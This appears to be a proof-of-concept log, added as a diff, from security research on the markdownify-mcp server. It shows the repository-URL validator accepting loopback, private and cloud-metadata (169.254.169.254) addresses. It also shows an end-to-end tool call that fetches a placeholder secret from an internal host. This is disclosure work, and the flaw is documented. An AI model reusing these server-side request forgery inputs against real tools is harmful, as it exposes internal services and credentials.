@@ -1,0 +1,28 @@
+[*] Target: /home/teycir/ResearchAIRedTeam/markdownify-mcp
+[*] Repo URL (attacker-controlled, points at 'internal' host): https://127.0.0.1:18443/o/internal.git
+
+=== Stage A1: repomix isValidRemoteValue accepts internal destinations ===
+ACCEPTED https://127.0.0.1/owner/repo
+ACCEPTED https://169.254.169.254/latest/meta-data/x/y
+ACCEPTED https://localhost:3000/gitea/user/repo
+ACCEPTED https://10.0.0.5/internal/repo.git
+OK: internal destinations accepted
+
+=== Stage A2: validateRepoUrl performs no destination check ===
+(src/utils.ts:71-87 — scheme check only; no private-ip call exists in the
+ function body, unlike validateUrl at utils.ts:59-69 used by safeFetch)
+    5:import is_ip_private from "private-ip";
+    64:  if (is_ip_private(parsed.hostname)) {
+
+=== Stage B: end-to-end MCP tools/call ===
+[*] spawning real server: bun src/index.ts (cwd=/home/teycir/ResearchAIRedTeam/markdownify-mcp)
+[*] invoking git-repo-to-markdown {url: https://127.0.0.1:18443/o/internal.git}
+[*] initialize -> {
+  name: "mcp-markdownify-server",
+  version: "0.1.0",
+}
+[*] tools/call git-repo-to-markdown url=https://127.0.0.1:18443/o/internal.git
+[*] isError: false
+[*] output bytes: 1690
+[+] VULNERABLE: tool returned internal repo secret:
+    INTERNAL-SECRET-12345 api_key=sk-live-xyz
